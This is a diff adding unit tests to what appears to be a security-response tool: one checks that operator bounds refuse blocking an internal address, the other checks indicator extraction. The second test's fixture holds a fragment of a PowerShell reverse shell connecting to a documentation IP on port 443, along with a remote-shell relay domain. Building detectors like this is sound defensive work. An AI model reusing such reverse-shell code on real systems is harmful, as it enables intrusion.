@@ -368,3 +368,27 @@ class Problems(Base):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class Bounds(Base):
+    def test_the_pursue_tables_bounds_refuse_an_internal_address_and_it_is_never_offered(self):
+        self.configure(pursue='bounds = { block_destination = { address = { not_in_cidr = ["10.0.0.0/8"] } } }')
+        self.main = [tools(READ), report(), tools(call("block_destination", 5, host="wks07", address="10.0.9.5")),
+                     tools(FILL)]
+        self.alert()
+        self.watch()
+        c = self.case()
+        self.assertTrue(any("outside the operator's bounds" in a.result for a in c.actions.values() if a.state == "refused"))
+        self.assertEqual(c.state, "contained")
+
+
+class Indicators(unittest.TestCase):
+    def test_code_that_looks_like_a_domain_is_not_searched_as_an_indicator(self):
+        from fletch.pursuit import _indicator_shaped
+        q = ('ScriptBlock="$c=New-Object Net.Sockets.TCPClient(\'203.0.113.66\',443);$s=$c.GetStream();'
+             '[text.encoding]::ASCII.GetString($b,0,$i)" query=gs.thc.org')
+        for tok, kind in (("c.getstream", "domain"), ("net.sockets.tcpclient", "domain"), ("::a", "ip"),
+                          ("ascii.getstring", "domain")):
+            self.assertFalse(_indicator_shaped(tok, kind, q), tok)
+        for tok, kind in (("gs.thc.org", "domain"), ("203.0.113.66", "ip"), ("2001:db8::1", "ip")):
+            self.assertTrue(_indicator_shaped(tok, kind, q), tok)
